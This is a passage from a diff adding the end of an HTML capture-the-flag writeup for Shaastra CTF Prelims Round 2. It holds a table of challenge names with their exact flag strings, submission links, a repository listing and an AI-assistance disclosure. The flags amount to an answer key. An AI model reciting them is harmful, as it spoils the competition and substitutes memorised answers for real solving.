+<tr><td>5</td><td>misc</td><td>Bananino</td><td><code>Shaastra{k3y_g3n_m4k3s_m3_d1zzy}</code></td><td>Benedict</td></tr>
+<tr><td>6</td><td>misc</td><td>Maze_puzzle</td><td><code>Shaastra{y0u_3sc4p3d_th3_gl4d3_n0w_run_m4z3_runn3r}</code></td><td>Benedict</td></tr>
+<tr><td>7</td><td>pwn</td><td>ERROR 404!</td><td><code>Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}</code></td><td>Benedict</td></tr>
+<tr><td>8</td><td>pwn</td><td>DYnasty</td><td><code>Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}</code></td><td>Benedict</td></tr>
+<tr><td>9</td><td>web</td><td>Laggy Tetris</td><td><code>Shaastra{n3v3r_g0nn4_g1v3_y0u_4n_I_p13c3}</code></td><td>Benedict</td></tr>
+<tr><td>10</td><td>web</td><td>Php Login</td><td><code>Shaastra{w0w_u_g03_y03r_a45w3r}</code></td><td>George</td></tr>
+<tr><td>11</td><td>web</td><td>404</td><td><code>Shaastra{th353_4r3_n0t_th3_p4g3s_y0u_4r3_l00k1ng_f0r}</code></td><td>George</td></tr>
+<tr><td>12</td><td>web</td><td>Aetherion Dynamics</td><td><code>Shaastra{Wh1ch_D3v_L3ft_D3bug_M0d3_F1r3_H1m}</code></td><td>George</td></tr>
+<tr><td>13</td><td>osint</td><td>Judgment Day</td><td><code>Shaastra{end.of.the.world.secret}</code></td><td>George</td></tr>
+<tr><td>14</td><td>osint</td><td>Git World</td><td><code>Shaastra{m@ster_!n_g1t_commit}</code></td><td>George</td></tr>
+<tr><td>15</td><td>osint</td><td>Scan Mania</td><td><code>Shaastra{Th!s_1s_the_fl@g}</code></td><td>George</td></tr>
+<tr><td>16</td><td>osint</td><td>Every Clue Counts</td><td><code>Shaastra{900_NICOLLET_MALL}</code></td><td>George</td></tr>
+</table>
+
+<h1>Submission Links</h1>
+<div class="callout links">
+<p><strong>Team:</strong> Bit By Bit — Benedict Chacko Mathew &amp; George Raju</p>
+<p><strong>Benedict — AI chat:</strong> <a href="https://share.gemini.google/Ta1QK7TcjX7C">https://share.gemini.google/Ta1QK7TcjX7C</a></p>
+<p><strong>George — AI chat:</strong> <a href="https://share.gemini.google/aC0XkgccLXxj">https://share.gemini.google/aC0XkgccLXxj</a></p>
+<p><strong>Benedict — GitHub working directory:</strong> <a href="https://github.com/The-Peacemaker/Shaastra-CTF">https://github.com/The-Peacemaker/Shaastra-CTF</a></p>
+<p><strong>George — GitHub working directory:</strong> <a href="https://github.com/The-Peacemaker/Shaastra-CTF-George">https://github.com/The-Peacemaker/Shaastra-CTF-George</a></p>
+<p><strong>Final combined writeup (this PDF):</strong> <a href="https://github.com/The-Peacemaker/Shaastra-CTF/blob/main/Bit_By_Bit_Shaastra_CTF_Final_Writeup.pdf">https://github.com/The-Peacemaker/Shaastra-CTF/blob/main/Bit_By_Bit_Shaastra_CTF_Final_Writeup.pdf</a></p>
+</div>
+
+<h2>Repository contents</h2>
+<ul>
+  <li><code>Bit_By_Bit_Shaastra_CTF_Final_Writeup.pdf</code> — this combined writeup.</li>
+  <li><code>WRITEUPS/</code> — individual Markdown writeups for every challenge.</li>
+  <li><code>work/benedict/</code> — solve scripts, probes and notes for Benedict's challenges.</li>
+  <li><code>work/george/</code> — solve scripts, probes and notes for George's challenges.</li>
+  <li><code>scripts/</code> — toolkit and the PDF build script.</li>
+  <li><code>challenge/</code> — the challenge files we were given.</li>
+</ul>
+
+<h2>AI-assisted workflow disclosure</h2>
+<p>Both Gemini chats linked above start with the team disclosure (team name, both members, event). They document how we used an AI assistant as a technical writing and code-review copilot after and during the event: explaining the weaknesses, drafting writeup sections, and reviewing/structuring the solver logic. Every flag was obtained from the actual challenge infrastructure, and every script in the repository was run and verified locally or against the challenge service.</p>
+
+<p class="small">Prepared for the Shaastra CTF Prelims Round 2 submission. All challenge targets were part of the authorized event; all OSINT personas were fictional and we did not contact any real person or service.</p>
+</div>
+
+</body>
+</html>
